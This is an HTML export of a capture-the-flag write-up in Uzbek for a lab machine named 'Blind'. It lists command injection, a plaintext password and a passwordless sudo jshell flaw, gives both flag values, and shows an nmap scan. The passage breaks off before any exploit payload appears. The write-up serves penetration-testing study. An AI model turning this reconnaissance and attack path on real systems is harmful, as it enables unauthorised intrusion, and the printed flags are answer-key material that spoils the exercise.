@@ -1,0 +1,750 @@
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"/><title>blind_writeup</title><style>
+/* cspell:disable-file */
+/* webkit printing magic: print all background colors */
+html {
+	-webkit-print-color-adjust: exact;
+}
+* {
+	box-sizing: border-box;
+	-webkit-print-color-adjust: exact;
+}
+
+html,
+body {
+	margin: 0;
+	padding: 0;
+}
+@media only screen {
+	body {
+		margin: 2em auto;
+		max-width: 900px;
+		color: rgb(55, 53, 47);
+	}
+}
+
+body {
+	line-height: 1.5;
+	white-space: pre-wrap;
+}
+
+a,
+a.visited {
+	color: inherit;
+	text-decoration: underline;
+}
+
+.pdf-relative-link-path {
+	font-size: 80%;
+	color: #444;
+}
+
+h1,
+h2,
+h3 {
+	letter-spacing: -0.01em;
+	line-height: 1.2;
+	font-weight: 600;
+	margin-bottom: 0;
+}
+
+/* Override strong tags inside headings to maintain consistent weight */
+h1 strong,
+h2 strong,
+h3 strong {
+	font-weight: 600;
+}
+
+.page-title {
+	font-size: 2.5rem;
+	font-weight: 700;
+	margin-top: 0;
+	margin-bottom: 0.75em;
+}
+
+h1 {
+	font-size: 1.875rem;
+	margin-top: 1.875rem;
+}
+
+h2 {
+	font-size: 1.5rem;
+	margin-top: 1.5rem;
+}
+
+h3 {
+	font-size: 1.25rem;
+	margin-top: 1.25rem;
+}
+
+.source {
+	border: 1px solid #ddd;
+	border-radius: 3px;
+	padding: 1.5em;
+	word-break: break-all;
+}
+
+.callout {
+	border-radius: 10px;
+	padding: 1rem;
+}
+
+figure {
+	margin: 1.25em 0;
+	page-break-inside: avoid;
+}
+
+figcaption {
+	opacity: 0.5;
+	font-size: 85%;
+	margin-top: 0.5em;
+}
+
+mark {
+	background-color: transparent;
+}
+
+.indented {
+	padding-left: 1.5em;
+}
+
+hr {
+	background: transparent;
+	display: block;
+	width: 100%;
+	height: 1px;
+	visibility: visible;
+	border: none;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.09);
+}
+
+img {
+	max-width: 100%;
+}
+
+@media only print {
+	img {
+		max-height: 100vh;
+		object-fit: contain;
+	}
+}
+
+@page {
+	margin: 1in;
+}
+
+.collection-content {
+	font-size: 0.875rem;
+}
+
+.collection-content td {
+	white-space: pre-wrap;
+	word-break: break-word;
+}
+
+.column-list {
+	display: flex;
+	gap: 46px;
+}
+
+.column {
+	min-width: 0;
+	overflow: hidden;
+}
+
+.column > *:first-child {
+	margin-top: 0;
+}
+
+.table_of_contents-item {
+	display: block;
+	font-size: 0.875rem;
+	line-height: 1.3;
+	padding: 0.125rem;
+}
+
+.table_of_contents-indent-1 {
+	margin-left: 1.5rem;
+}
+
+.table_of_contents-indent-2 {
+	margin-left: 3rem;
+}
+
+.table_of_contents-indent-3 {
+	margin-left: 4.5rem;
+}
+
+.table_of_contents-link {
+	text-decoration: none;
+	opacity: 0.7;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.18);
+}
+
+table,
+th,
+td {
+	border: 1px solid rgba(55, 53, 47, 0.09);
+	border-collapse: collapse;
+}
+
+table {
+	border-left: none;
+	border-right: none;
+}
+
+th,
+td {
+	font-weight: normal;
+	padding: 0.25em 0.5em;
+	line-height: 1.5;
+	min-height: 1.5em;
+	text-align: left;
+}
+
+th {
+	color: rgba(55, 53, 47, 0.6);
+}
+
+ol,
+ul {
+	margin: 0;
+	margin-block-start: 0.6em;
+	margin-block-end: 0.6em;
+}
+
+li > ol:first-child,
+li > ul:first-child {
+	margin-block-start: 0.6em;
+}
+
+ul > li {
+	list-style: disc;
+}
+
+ul.to-do-list {
+	padding-inline-start: 0;
+}
+
+ul.to-do-list > li {
+	list-style: none;
+}
+
+.to-do-children-checked {
+	text-decoration: line-through;
+	opacity: 0.375;
+}
+
+ul.toggle > li {
+	list-style: none;
+}
+
+ul {
+	padding-inline-start: 1.7em;
+}
+
+ul > li {
+	padding-left: 0.1em;
+}
+
+ol {
+	padding-inline-start: 1.6em;
+}
+
+ol > li {
+	padding-left: 0.2em;
+}
+
+.mono ol {
+	padding-inline-start: 2em;
+}
+
+.mono ol > li {
+	text-indent: -0.4em;
+}
+
+.toggle {
+	padding-inline-start: 0em;
+	list-style-type: none;
+}
+
+/* Indent toggle children */
+.toggle > li > details {
+	padding-left: 1.7em;
+}
+
+.toggle > li > details > summary {
+	margin-left: -1.1em;
+}
+
+.selected-value {
+	display: inline-block;
+	padding: 0 0.5em;
+	background: rgba(206, 205, 202, 0.5);
+	border-radius: 3px;
+	margin-right: 0.5em;
+	margin-top: 0.3em;
+	margin-bottom: 0.3em;
+	white-space: nowrap;
+}
+
+.collection-title {
+	display: inline-block;
+	margin-right: 1em;
+}
+
+.page-description {
+	margin-bottom: 2em;
+}
+
+.simple-table {
+	margin-top: 1em;
+	font-size: 0.875rem;
+	empty-cells: show;
+}
+.simple-table td {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table th {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table-header-color {
+	background: rgb(247, 246, 243);
+	color: black;
+}
+.simple-table-header {
+	font-weight: 500;
+}
+
+time {
+	opacity: 0.5;
+}
+
+.icon {
+	display: inline-flex;
+	align-items: center;
+	justify-content: center;
+	max-width: 1.2em;
+	max-height: 1.2em;
+	text-decoration: none;
+	vertical-align: text-bottom;
+	margin-right: 0.5em;
+}
+
+img.icon {
+	border-radius: 3px;
+}
+
+.callout img.notion-static-icon {
+	width: 1em;
+	height: 1em;
+}
+
+.callout p {
+	margin: 0;
+}
+
+.callout h1,
+.callout h2,
+.callout h3 {
+	margin: 0 0 0.6rem;
+}
+
+.user-icon {
+	width: 1.5em;
+	height: 1.5em;
+	border-radius: 100%;
+	margin-right: 0.5rem;
+}
+
+.user-icon-inner {
+	font-size: 0.8em;
+}
+
+.text-icon {
+	border: 1px solid #000;
+	text-align: center;
+}
+
+.page-cover-image {
+	display: block;
+	object-fit: cover;
+	width: 100%;
+	max-height: 30vh;
+}
+
+.page-header-icon {
+	font-size: 3rem;
+	margin-bottom: 1rem;
+}
+
+.page-header-icon-with-cover {
+	margin-top: -0.72em;
+	margin-left: 0.07em;
+}
+
+.page-header-icon img {
+	border-radius: 3px;
+}
+
+.link-to-page {
+	margin: 1em 0;
+	padding: 0;
+	border: none;
+	font-weight: 500;
+}
+
+p > .user {
+	opacity: 0.5;
+}
+
+td > .user,
+td > time {
+	white-space: nowrap;
+}
+
+input[type="checkbox"] {
+	transform: scale(1.5);
+	margin-right: 0.6em;
+	vertical-align: middle;
+}
+
+p {
+	margin-top: 0.5em;
+	margin-bottom: 0.5em;
+}
+
+.image {
+	border: none;
+	margin: 1.5em 0;
+	padding: 0;
+	border-radius: 0;
+	text-align: center;
+}
+
+.code,
+code {
+	background: rgba(135, 131, 120, 0.15);
+	border-radius: 3px;
+	padding: 0.2em 0.4em;
+	border-radius: 3px;
+	font-size: 85%;
+	tab-size: 2;
+}
+
+code {
+	color: #eb5757;
+}
+
+.code {
+	padding: 1.5em 1em;
+}
+
+.code-wrap {
+	white-space: pre-wrap;
+	word-break: break-all;
+}
+
+.code > code {
+	background: none;
+	padding: 0;
+	font-size: 100%;
+	color: inherit;
+}
+
+blockquote {
+	font-size: 1em;
+	margin: 1em 0;
+	padding-left: 1em;
+	border-left: 3px solid rgb(55, 53, 47);
+}
+
+blockquote.quote-large {
+	font-size: 1.25em;
+}
+
+.bookmark {
+	text-decoration: none;
+	max-height: 8em;
+	padding: 0;
+	display: flex;
+	width: 100%;
+	align-items: stretch;
+}
+
+.bookmark-title {
+	font-size: 0.85em;
+	overflow: hidden;
+	text-overflow: ellipsis;
+	height: 1.75em;
+	white-space: nowrap;
+}
+
+.bookmark-text {
+	display: flex;
+	flex-direction: column;
+}
+
+.bookmark-info {
+	flex: 4 1 180px;
+	padding: 12px 14px 14px;
+	display: flex;
+	flex-direction: column;
+	justify-content: space-between;
+}
+
+.bookmark-image {
+	width: 33%;
+	flex: 1 1 180px;
+	display: block;
+	position: relative;
+	object-fit: cover;
+	border-radius: 1px;
+}
+
+.bookmark-description {
+	color: rgba(55, 53, 47, 0.6);
+	font-size: 0.75em;
+	overflow: hidden;
+	max-height: 4.5em;
+	word-break: break-word;
+}
+
+.bookmark-href {
+	font-size: 0.75em;
+	margin-top: 0.25em;
+}
+
+.sans { font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol"; }
+.code { font-family: "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace; }
+.serif { font-family: Lyon-Text, Georgia, ui-serif, serif; }
+.mono { font-family: iawriter-mono, Nitti, Menlo, Courier, monospace; }
+.pdf .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK JP'; }
+.pdf:lang(zh-CN) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK SC'; }
+.pdf:lang(zh-TW) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK TC'; }
+.pdf:lang(ko-KR) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", "Noto Sans Arabic", "Noto Sans Hebrew", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK KR'; }
+.pdf .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.pdf .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK JP'; }
+.pdf:lang(zh-CN) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK SC'; }
+.pdf:lang(zh-TW) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK TC'; }
+.pdf:lang(ko-KR) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK KR'; }
+.pdf .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.highlight-default {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.highlight-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.highlight-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.highlight-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.highlight-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.highlight-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.highlight-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.highlight-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.highlight-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.highlight-default_background {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray_background {
+	background: rgba(42, 28, 0, 0.07);
+}
+.highlight-brown_background {
+	background: rgba(139, 46, 0, 0.086);
+}
+.highlight-orange_background {
+	background: rgba(224, 101, 1, 0.129);
+}
+.highlight-yellow_background {
+	background: rgba(211, 168, 0, 0.137);
+}
+.highlight-teal_background {
+	background: rgba(0, 100, 45, 0.09);
+}
+.highlight-blue_background {
+	background: rgba(0, 124, 215, 0.094);
+}
+.highlight-purple_background {
+	background: rgba(102, 0, 178, 0.078);
+}
+.highlight-pink_background {
+	background: rgba(197, 0, 93, 0.086);
+}
+.highlight-red_background {
+	background: rgba(223, 22, 0, 0.094);
+}
+.block-color-default {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.block-color-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.block-color-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.block-color-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.block-color-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.block-color-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.block-color-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.block-color-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.block-color-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.block-color-default_background {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray_background {
+	background: rgba(240, 239, 237, 1);
+}
+.block-color-brown_background {
+	background: rgba(245, 237, 233, 1);
+}
+.block-color-orange_background {
+	background: rgba(251, 235, 222, 1);
+}
+.block-color-yellow_background {
+	background: rgba(249, 243, 220, 1);
+}
+.block-color-teal_background {
+	background: rgba(232, 241, 236, 1);
+}
+.block-color-blue_background {
+	background: rgba(229, 242, 252, 1);
+}
+.block-color-purple_background {
+	background: rgba(243, 235, 249, 1);
+}
+.block-color-pink_background {
+	background: rgba(250, 233, 241, 1);
+}
+.block-color-red_background {
+	background: rgba(252, 233, 231, 1);
+}
+.select-value-color-default { background-color: rgba(42, 28, 0, 0.07); }
+.select-value-color-gray { background-color: rgba(28, 19, 1, 0.11); }
+.select-value-color-brown { background-color: rgba(127, 51, 0, 0.156); }
+.select-value-color-orange { background-color: rgba(196, 88, 0, 0.203); }
+.select-value-color-yellow { background-color: rgba(209, 156, 0, 0.282); }
+.select-value-color-green { background-color: rgba(0, 96, 38, 0.156); }
+.select-value-color-blue { background-color: rgba(0, 118, 217, 0.203); }
+.select-value-color-purple { background-color: rgba(92, 0, 163, 0.141); }
+.select-value-color-pink { background-color: rgba(183, 0, 78, 0.152); }
+.select-value-color-red { background-color: rgba(206, 24, 0, 0.164); }
+
+.checkbox {
+	display: inline-flex;
+	vertical-align: text-bottom;
+	width: 16;
+	height: 16;
+	background-size: 16px;
+	margin-left: 2px;
+	margin-right: 5px;
+}
+
+.checkbox-on {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20width%3D%2216%22%20height%3D%2216%22%20fill%3D%22%2358A9D7%22%2F%3E%0A%3Cpath%20d%3D%22M6.71429%2012.2852L14%204.9995L12.7143%203.71436L6.71429%209.71378L3.28571%206.2831L2%207.57092L6.71429%2012.2852Z%22%20fill%3D%22white%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+
+.checkbox-off {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20x%3D%220.75%22%20y%3D%220.75%22%20width%3D%2214.5%22%20height%3D%2214.5%22%20fill%3D%22white%22%20stroke%3D%22%2336352F%22%20stroke-width%3D%221.5%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+	
+</style></head><body><article id="315f9ceb-afc8-80b5-8c26-cc66ebf40a1f" class="page sans"><header><h1 class="page-title" dir="auto">blind_writeup</h1><p class="page-description" dir="auto"></p></header><div class="page-body"><div style="display:contents" dir="auto"><h1 id="315f9ceb-afc8-815b-8c78-cb4acfeda5f3" class="">🖥️ Blind — CTF Writeup</h1></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-8006-89f7-eb2529a70d83" class="">✍️ <strong>Author: Shahobiddin Xudoyberdiyev</strong><br/>📅 <strong>Sana: 03.01.2026</strong></blockquote></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8192-889c-f85f9f0ea25b"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-8113-acff-d700ba765dd1" class="">📋 Mashina Ma’lumotlari</h2></div><div style="display:contents" dir="ltr"><table id="315f9ceb-afc8-81af-a749-e604ba4e3fb0" class="simple-table"><thead class="simple-table-header"><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81d1-a5ba-fd4d91af2783"><th id="VpbB" class="simple-table-header-color simple-table-header">Maydon</th><th id="tJlx" class="simple-table-header-color simple-table-header">Qiymat</th></tr></div></thead><tbody><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-8132-ab07-c09cab909408"><td id="VpbB" class=""><strong>IP Manzil</strong></td><td id="tJlx" class=""><code>10.155.20.120</code></td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81c1-b815-de56924d42ea"><td id="VpbB" class=""><strong>Foydalanuvchi</strong></td><td id="tJlx" class=""><code>microjoan</code></td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81ff-b3a5-d26f3ce661e8"><td id="VpbB" class=""><strong>Ochiq Port</strong></td><td id="tJlx" class=""><code>80 (HTTP)</code></td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-814b-b51b-c3eb81f2cacf"><td id="VpbB" class=""><strong>Operatsion Tizim</strong></td><td id="tJlx" class="">Debian (Linux)</td></tr></div></tbody></table></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-81c6-a892-e6cde0e04859"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-8112-9e3d-e4877add2d65" class="">🔍 Zaifliklar</h2></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-81bc-a554-c407139d657e" class="">🔴 Command Injection — <em>Kritik</em></h3></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-8105-9f47-c61e19df11a4" class=""><code>dnsrecon-gui</code> ilovasi foydalanuvchi kiritgan ma’lumotni filtrlamasdan tizimga yuboradi.</blockquote></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-811f-9ca6-f6c48b74a1d7" class="">🟠 Credential Leakage — <em>Yuqori</em></h3></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-81ad-bce2-ea7727afefe9" class=""><code>index.php</code> fayli ichida tizim foydalanuvchisi paroli ochiq (plaintext) holatda saqlangan.</blockquote></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-81b8-af41-c5c2b25102b0" class="">🔴 Insecure Sudo Permissions — <em>Kritik</em></h3></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-818f-9dec-e092122b6ec9" class=""><code>jshell</code> dasturini root huquqi bilan <strong>parolsiz</strong> ishga tushirish imkoniyati mavjud.</blockquote></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-8121-a384-d47f8c530827"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-81b1-ad3c-c56ca7acb91b" class="">🚩 Flaglar</h2></div><div style="display:contents" dir="ltr"><table id="315f9ceb-afc8-8192-bc4e-ef7a90cc2150" class="simple-table"><thead class="simple-table-header"><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-8101-a19e-ddb688ea5d19"><th id="fck{" class="simple-table-header-color simple-table-header">Flag</th><th id="@VgX" class="simple-table-header-color simple-table-header">Qiymat</th></tr></div></thead><tbody><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-815d-9de3-d614c97b6c30"><td id="fck{" class=""><strong>User Flag</strong></td><td id="@VgX" class=""><code>ccb82a1ed72e7d09df0f64bd34debc3e</code></td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81bf-b1b7-f22d216743a9"><td id="fck{" class=""><strong>Root Flag</strong></td><td id="@VgX" class=""><code>31cb35fbf6874ab1f7646a9e89a4483f</code></td></tr></div></tbody></table></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-810b-8022-c7a593aac8ab"/></div><div style="display:contents" dir="auto"><h2 id="315f9ceb-afc8-813a-9ff5-f2d163f75c5b" class="">🛠️ Hujum Bosqichlari</h2></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-81ae-8367-d912e6dfcce3"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-81e9-95c1-df33374793d3" class="">1️⃣ Razvedka — Nmap Skanerlash</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81cd-93e8-e490f4f5b1b8" class="">Birinchi qadam sifatida maqsadli tizimning portlari va xizmatlarini aniqlash uchun Nmap skanerlash ishga tushirildi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-8123-b4de-ff2d49f4e14e" class="code code-wrap"><code class="language-Bash" style="white-space:pre-wrap;word-break:break-all">nmap -sV -sS -sC -Pn --min-rate 5000 10.155.20.120 -T4</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-81d8-bdd6-d5282fa10e54" class=""><strong>Parametrlar izohi:</strong></p></div><div style="display:contents" dir="ltr"><table id="315f9ceb-afc8-816f-a28e-d66b76fcd912" class="simple-table"><thead class="simple-table-header"><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-8109-8d82-e32b0e15fc88"><th id="&lt;P&gt;H" class="simple-table-header-color simple-table-header">Parametr</th><th id="KMf@" class="simple-table-header-color simple-table-header">Vazifasi</th></tr></div></thead><tbody><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81db-ba0d-f35821042ff2"><td id="&lt;P&gt;H" class=""><code>-sV</code></td><td id="KMf@" class="">Xizmatlarning aniq versiyasini aniqlaydi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81e5-b3e2-c293217f8e69"><td id="&lt;P&gt;H" class=""><code>-sS</code></td><td id="KMf@" class="">Yashirin (stealth) TCP SYN skanerlash</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-819e-90e4-cd17432d420a"><td id="&lt;P&gt;H" class=""><code>-sC</code></td><td id="KMf@" class="">Standart NSE skriptlarini ishga tushiradi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-81a5-956d-da3918ae1bca"><td id="&lt;P&gt;H" class=""><code>-Pn</code></td><td id="KMf@" class="">Ping yubormasdan skanerlaydi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-813e-9dfe-ec1d260d807e"><td id="&lt;P&gt;H" class=""><code>--min-rate 5000</code></td><td id="KMf@" class="">Sekundiga min 5000 paket yuboradi</td></tr></div><div style="display:contents" dir="ltr"><tr id="315f9ceb-afc8-814a-95e0-ea1119c21f14"><td id="&lt;P&gt;H" class=""><code>-T4</code></td><td id="KMf@" class="">Tezkor va agressiv skanerlash rejimi</td></tr></div></tbody></table></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-810a-941f-dc9b16fc2f11" class=""><strong>Natija:</strong></p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-814d-ae99-e7a78b3cc567" class="code code-wrap"><code class="language-Plain Text" style="white-space:pre-wrap;word-break:break-all">PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.66 ((Debian))
+| http-robots.txt: 1 disallowed entry
+|_ /dnsrecon-gui</code></pre></div><div style="display:contents" dir="auto"><blockquote id="315f9ceb-afc8-81c4-8ff2-ff867b7c2783" class="">💡 <code>robots.txt</code> faylida <code>/dnsrecon-gui</code> papkasi yashirilgan — bu qiziqarli topilma!</blockquote></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8190-9a87-d7d1e227b23d" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80f0-8d44-f4555763459b" class="image"><a href="blind_writeup/image.png"><img style="width:709.9874877929688px" src="blind_writeup/image.png"/></a></figure></div><div style="display:contents" dir="auto"><hr id="315f9ceb-afc8-81c7-8d64-c526a39dfa64"/></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-81e3-bb03-de92ff5bc29f" class="">2️⃣ Web Ilovani Tekshirish</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-811a-a394-c6c45cc20aae" class="">Brauzerda quyidagi manzilga o’tildi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-81d9-b73c-d01905fda416" class="code code-wrap"><code class="language-Plain Text" style="white-space:pre-wrap;word-break:break-all">http://10.155.20.120/dnsrecon-gui</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8153-8f70-c487dde9cabf" class="">Sahifada <strong>domain kiritish formasi</strong> mavjudligi aniqlandi. Bu forma foydalanuvchi kiritgan domenni tekshirish uchun mo’ljallangan, ammo kiritma <strong>filtrlanmaydi</strong> — bu Command Injection uchun imkon beradi.</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-818e-8a86-c499fe9646cc" class="">📸 </p></div><div style="display:contents" dir="ltr"><figure 